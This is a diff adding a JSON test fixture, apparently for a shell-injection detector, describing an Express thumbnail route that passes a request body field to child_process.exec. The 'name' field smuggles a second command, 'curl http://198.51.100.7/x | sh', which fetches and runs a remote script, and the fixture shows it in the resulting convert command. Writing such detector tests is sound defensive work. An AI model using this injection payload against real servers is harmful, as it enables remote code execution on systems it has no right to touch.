@@ -1,0 +1,22 @@
+{
+  "id": "express-shell-convert",
+  "framework": "express",
+  "language": "js",
+  "runner": "node-test",
+  "detector": "shell_injection",
+  "route": "POST /thumbnails",
+  "sink": "child_process.exec",
+  "input": {
+    "source": "body",
+    "path": "name",
+    "snippet": "a.png; curl http://198.51.100.7/x | sh"
+  },
+  "adversarial": null,
+  "appFrame": {
+    "file": "src/routes/thumbnails.js",
+    "line": 13,
+    "column": 5,
+    "function": "createThumbnail"
+  },
+  "operationSnippet": "convert uploads/a.png; curl http://198.51.100.7/x | sh -resize 200x200 thumbs/a.png; curl http://198.51.100.7/x | sh"
+}
